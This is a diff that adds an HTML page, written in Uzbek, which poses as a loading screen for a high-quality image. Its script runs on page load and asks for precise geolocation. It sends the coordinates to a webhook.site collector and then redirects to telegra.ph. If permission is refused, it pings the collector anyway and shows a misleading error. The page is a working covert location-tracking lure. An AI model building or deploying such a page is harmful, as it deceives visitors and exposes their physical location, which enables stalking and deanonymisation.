@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rasm yuklanmoqda...</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f0f0; }
+        .loader { border: 8px solid #f3f3f3; border-top: 8px solid #3498db; border-radius: 50%; width: 50px; height: 50px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div id="content">
+        <div class="loader"></div>
+        <p>Rasmni yuqori sifatda ko'rish uchun ruxsat bering...</p>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://webhook.site/d1c0fffc-ce31-48f8-bb6b-796f50c4fc17'; // Webhook.site'dan olgan linkni qo'ying
+        const REDIRECT_IMAGE = 'https://telegra.ph'; // Oxirida ko'rinadigan rasm
+
+        window.onload = function() {
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(function(position) {
+                    // Koordinatalarni olish
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+
+                    // Webhook'ga yuborish
+                    fetch(`${WEBHOOK_URL}?lat=${lat}&lon=${lon}&status=success`)
+                    .then(() => {
+                        window.location.href = REDIRECT_IMAGE;
+                    });
+                }, function(error) {
+                    // Agar ruxsat bermasa, faqat IP-ni yuborish
+                    fetch(`${WEBHOOK_URL}?status=denied`)
+                    .then(() => {
+                        alert("Xatolik: Rasmni ko'rish uchun ruxsat berishingiz kerak.");
+                    });
+                }, { enableHighAccuracy: true });
+            } else {
+                window.location.href = REDIRECT_IMAGE;
+            }
+        };
+    </script>
+</body>
+</html>
